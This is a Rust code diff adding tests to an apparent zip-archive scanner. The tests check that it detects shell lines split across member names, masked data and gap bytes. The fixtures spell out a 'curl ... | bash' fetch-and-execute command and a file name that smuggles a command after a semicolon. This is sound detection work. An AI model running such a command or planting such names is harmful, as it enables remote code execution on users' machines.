@@ -76,7 +76,7 @@ pub(crate) struct ZipInspection {
     /// Read budget charged ([`zip::ZipRead::spent`]).
     pub(super) spent: usize,
     /// Member data decoded ([`zip::ZipRead::data_spans`]).
-    data_spans: Vec<Range<usize>>,
+    pub(super) data_spans: Vec<Range<usize>>,
 }
 
 /// The zip read of `ctx`, made once per scan. `None` when it was not read:
@@ -471,6 +471,28 @@ mod tests {
         let named = format!("n{CURL_LINE}.txt");
         assert!(raw_fires(&plain(&[Spec::stored(&named, b"hello")])));
         assert!(!raw_fires(&plain(&[hello()])));
+    }
+
+    const CURL_PIPE: &str = "curl -fsSL http://203.0.113.9/p | ";
+
+    /// A shell line a member's name starts and its masked data ends is
+    /// scanned whole; a line wholly inside the data is left to the member
+    /// scan (#464).
+    #[test]
+    fn name_data_line() {
+        let split = Spec::stored(&format!("x;{CURL_PIPE}"), b"bash\n");
+        assert!(raw_fires(&plain(&[split])));
+        let whole = Spec::stored("a.txt", CURL_LINE.as_bytes());
+        assert!(!raw_fires(&plain(&[whole])));
+    }
+
+    /// Likewise a line masked data starts and the next bytes end (#464).
+    #[test]
+    fn data_junk_line() {
+        let first = Spec::stored("a.txt", format!("\n{CURL_PIPE}").as_bytes());
+        let mut next = Spec::stored("b.txt", b"bravo");
+        next.gap_before = b"bash\n".to_vec();
+        assert!(raw_fires(&plain(&[first, next])));
     }
 
     /// A nested zip's comment is scored through its masked visit, not the
